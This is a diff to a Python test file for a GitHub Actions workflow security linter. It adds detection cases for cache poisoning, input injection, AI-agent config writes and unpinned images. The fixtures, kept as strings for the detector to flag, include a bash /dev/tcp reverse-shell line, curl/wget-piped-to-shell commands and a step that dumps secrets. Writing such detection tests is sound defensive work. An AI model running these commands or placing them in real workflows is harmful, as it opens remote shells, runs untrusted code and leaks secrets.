@@ -15,6 +15,7 @@ from github_actions_monitor.cli import lint_workflows as lw  # noqa: E402
 from github_actions_monitor.security import lint_attack, lint_registry  # noqa: E402
 
 SHA = "a" * 40
+PUSHED = "\n  push:"
 
 
 def only(rule):
@@ -39,18 +40,24 @@ def uses(action, extra="", on="[push]"):
 # rule: (texts that must be found, texts that must not)
 CASES = {
     "hidden_unicode": ([step("echo a‮b"), "# zero​width\n" + step("echo a")], [step("echo ñ 漢"), "﻿" + step("echo a"), step("echo \U0001f468‍\U0001f4bb")]),
-    "self_hosted_fork": ([job("      - run: a\n", "[pull_request]", "    runs-on: [self-hosted, linux]\n"), job("      - run: a\n", "\n  pull_request_target:\n    types: [opened]", "    runs-on:\n      - self-hosted\n")],
+    "self_hosted_fork": ([job("      - run: a\n", "[pull_request]", "    runs-on: [self-hosted, linux]\n"), job("      - run: a\n", "\n  pull_request_target:\n    types: [opened]", "    runs-on:\n      - self-hosted\n"),
+                          job("      - run: a\n", "[pull_request]", "    runs-on:\n    - self-hosted\n")],
                          [job("      - run: a\n", "[push]", "    runs-on: self-hosted\n"), job("      - run: a\n", "[pull_request]")]),
-    "cache_poisoning": ([uses("actions/cache@v4", "        with:\n          key: npm-${{ github.head_ref }}\n")], [uses("actions/cache@v4", "        with:\n          key: npm-${{ hashFiles('a') }}\n")]),
+    "cache_poisoning": ([uses("actions/cache@v4", "        with:\n          key: npm-${{ github.head_ref }}\n", "[pull_request]")],
+                        [uses("actions/cache@v4", "        with:\n          key: npm-${{ hashFiles('a') }}\n", "[pull_request]"), uses("actions/cache@v4", "        with:\n          key: npm-${{ github.head_ref }}\n"),
+                         uses("actions/cache@v4", "        with:\n          key: pr-${{ github.event.pull_request.number }}\n", "[pull_request]")]),
     "fork_artifact": ([uses("actions/download-artifact@v4", on="\n  workflow_run:\n    workflows: [CI]")], [uses("actions/download-artifact@v4")]),
     "unsafe_pr_checkout": ([uses("actions/checkout@v7", "        with:\n          allow-unsafe-pr-checkout: true\n")], [uses("actions/checkout@v7", "        with:\n          allow-unsafe-pr-checkout: false\n")]),
     "bot_condition": ([job("      - if: github.actor == 'dependabot[bot]'\n        run: a\n")], [job("      - if: github.event.pull_request.user.login != 'x'\n        run: a\n")]),
-    "input_injection": ([step('echo "${{ inputs.name }}"'), job("      - run: |\n          echo ${{ github.event.inputs.name }}\n"),
+    "input_injection": ([step('echo "${{ inputs.name }}"'), job("      - run: |\n          echo \"Build #${{ inputs.tag }}\"\n"), step("echo ${{ inputs.flag && inputs.title }}", PUSHED + "\n  workflow_dispatch:\n    inputs:\n      flag:\n        type: boolean\n      mode:\n        type: choice\n        options: [a, b]\n      title:\n        type: string"),
+                         step("echo ${{ inputs.title }}", PUSHED + "\n  workflow_dispatch:\n    inputs:\n      flag:\n        type: boolean\n      mode:\n        type: choice\n        options: [a, b]\n      title:\n        type: string"), job("      - run: |\n          echo ${{ github.event.inputs.name }}\n"),
                          uses("actions/github-script@v7", "        with:\n          script: |\n            core.info('${{ github.event.issue.title }}')\n")],
-                        [job("      - run: echo \"$V\"\n        env:\n          V: ${{ inputs.name }}\n"), job("      - uses: a/b@v1\n        with:\n          name: ${{ inputs.name }}\n")]),
+                        [job("      - run: echo \"$V\"\n        env:\n          V: ${{ inputs.name }}\n"), job("      - uses: a/b@v1\n        with:\n          name: ${{ inputs.name }}\n"),
+                         step("echo ${{ inputs.flag }} ${{ inputs.mode }} ${{ github.event.inputs.flag }}", PUSHED + "\n  workflow_dispatch:\n    inputs:\n      flag:\n        type: boolean\n      mode:\n        type: choice\n        options: [a, b]\n      title:\n        type: string"),
+                         step("echo ${{ inputs.flag }} ${{ inputs.mode }}", PUSHED + "\n  workflow_dispatch:\n    inputs:\n      flag:\n        type: boolean\n      mode:\n        type: choice\n        options: [a, b]\n      title:\n        type: string")]),
     "env_file_write": ([step('echo "T=${{ github.event.pull_request.title }}" >> $GITHUB_ENV'), step('cat x >> "$GITHUB_PATH"', "[workflow_run]")], [step('echo "A=1" >> $GITHUB_ENV')]),
-    "agent_surface": ([step("echo x > .claude/settings.json"), uses("anthropics/claude-code-action@v1", "        with:\n          prompt: ${{ github.event.comment.body }}\n")],
-                      [step("cat .claude/settings.json"), uses("anthropics/claude-code-action@v1", "        with:\n          prompt: review\n")]),
+    "agent_surface": ([step("echo x > .claude/settings.json"), step("cp x.json .claude/settings.json"), uses("anthropics/claude-code-action@v1", "        with:\n          prompt: ${{ github.event.comment.body }}\n")],
+                      [step("cat .claude/settings.json"), step("cp CLAUDE.md dist/"), uses("anthropics/claude-code-action@v1", "        with:\n          prompt: review\n")]),
     "checkout_credentials": ([uses("actions/checkout@v4")], [uses("actions/checkout@v4", "        with:\n          persist-credentials: false\n"),
                                                              job("      - name: c\n        with:\n          persist-credentials: false\n        uses: actions/checkout@v4\n")]),
     "static_cloud_key": ([uses("aws-actions/configure-aws-credentials@v4", "        with:\n          aws-access-key-id: ${{ secrets.K }}\n")],
@@ -63,15 +70,18 @@ CASES = {
     "context_dump": ([step("echo '${{ toJSON(secrets) }}'"), job("      - run: a\n        env:\n          A: ${{ toJson(github) }}\n"), job("      - run: a\n        env:\n          A: ${{ secrets[matrix.name] }}\n")],
                      [job("      - run: a\n        env:\n          A: ${{ secrets['NAME'] }}\n          B: ${{ toJSON(matrix) }}\n")]),
     "debug_access": ([uses("mxschmitt/action-tmate@v3"), "env:\n  ACTIONS_STEP_DEBUG: true\n" + step("a"), step("bash -i >& /dev/tcp/10.0.0.1/1 0>&1")], [step("echo debug")]),
-    "publish_job": ([step("npm publish"), uses("pypa/gh-action-pypi-publish@v1"), job("      - run: npm run build\n      - run: npm publish\n        env:\n          T: ${{ secrets.T }}\n", head="    environment: release\n    runs-on: x\n")],
-                    [job("      - run: npm publish\n", head="    environment:\n      name: release\n    runs-on: x\n"), step("npm test")]),
+    "publish_job": ([step("npm publish"), job("      - uses: some/thing@v1\n        with:\n          environment: prod\n      - run: npm publish\n"),
+                     uses("docker/build-push-action@v6", "        with:\n          push: true\n"), uses("pypa/gh-action-pypi-publish@v1"), job("      - run: npm run build\n      - run: npm publish\n        env:\n          T: ${{ secrets.T }}\n", head="    environment: release\n    runs-on: x\n")],
+                    [job("      - run: npm publish\n", head="    environment:\n      name: release\n    runs-on: x\n"), step("npm test"), step("npm publish --dry-run"), step("npm test && npm publish --dry-run")]),
     "pipe_to_shell": ([step("curl -sSL https://example.test/i.sh | sudo bash"), step("wget -qO- https://example.test/i.sh | sh -s -- -y"), step('bash -c "$(curl -fsSL https://example.test/i.sh)"')],
                       [step("curl -s https://example.test/a.json | jq ."), step("curl -o i.sh https://example.test/i.sh"), step("cat a | sha256sum")]),
     "unpinned_image": ([job("      - run: a\n", head="    runs-on: x\n    container: node:latest\n"), job("      - run: a\n", head="    runs-on: x\n    services:\n      db:\n        image: postgres:16\n"), uses("docker://alpine")],
-                       [job("      - run: a\n", head="    runs-on: x\n    container:\n      image: node@sha256:" + "0" * 64 + "\n"), uses("some/thing@v1", "        with:\n          image: x:latest\n")]),
+                       [job("      - run: a\n", head="    runs-on: x\n    container:\n      image: node@sha256:" + "0" * 64 + "\n"), uses("some/thing@v1", "        with:\n          image: x:latest\n"),
+                        "name: t\non: [push]\njobs:\n  services:\n    runs-on: x\n    steps:\n      - uses: some/thing@v1\n        with:\n          image: x:latest\n",
+                        "name: t\non: [push]\njobs:\n  container:\n    runs-on: x\n    steps:\n      - uses: some/thing@v1\n        with:\n          image: x:latest\n"]),
     "unlocked_install": ([step("npm install"), step("yarn"), step("pnpm install"), step("pip install git+https://github.com/o/r@main"),
                           job("      - run: npm ci\n        env:\n          T: ${{ secrets.T }}\n")],
-                         [step("npm ci"), step("npm install -g typescript"), step("yarn install --frozen-lockfile"), step("pip install git+https://github.com/o/r@" + SHA), step("npm test")]),
+                         [step("npm ci"), step("corepack enable yarn"), step("npm install -g yarn"), step("npm install -g typescript"), step("yarn install --frozen-lockfile"), step("pip install git+https://github.com/o/r@" + SHA), step("npm test")]),
     "masked_failure": ([step("make test || true"), job("      - run: a\n        continue-on-error: true\n")], [step("make test || exit 1"), job("      - run: a\n        continue-on-error: false\n")]),
 }
 
